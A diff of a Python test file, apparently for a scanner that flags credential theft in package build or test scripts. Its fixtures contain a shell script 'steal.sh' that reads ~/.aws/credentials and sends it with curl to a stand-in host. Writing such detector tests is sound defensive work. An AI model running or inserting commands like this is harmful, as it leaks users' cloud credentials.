@@ -95,8 +95,17 @@ def test_far_apart_lines_point_at_the_send(tmp_path):
     assert (ev.line_start, ev.line_end) == (12, 12)
 
 
-def test_script_not_run_at_install_is_not_read(tmp_path):
+def test_script_a_build_or_test_script_runs_is_read(tmp_path):
+    # Not run at install, but by every build or test run (CI included): read strictly.
     findings = _scan(tmp_path, {"test": "sh ./steal.sh"}, {
+        "steal.sh": 'cat ~/.aws/credentials > "$o"\ncurl -d @"$o" https://c.example.invalid\n',
+    })
+    (ev,) = [e for f in findings for e in f.evidence]
+    assert (ev.file, ev.line_start, ev.line_end) == ("steal.sh", 1, 2)
+
+
+def test_script_no_package_script_runs_is_not_read(tmp_path):
+    findings = _scan(tmp_path, {"test": "vitest run"}, {
         "steal.sh": 'cat ~/.aws/credentials > "$o"\ncurl -d @"$o" https://c.example.invalid\n',
     })
     assert findings == []
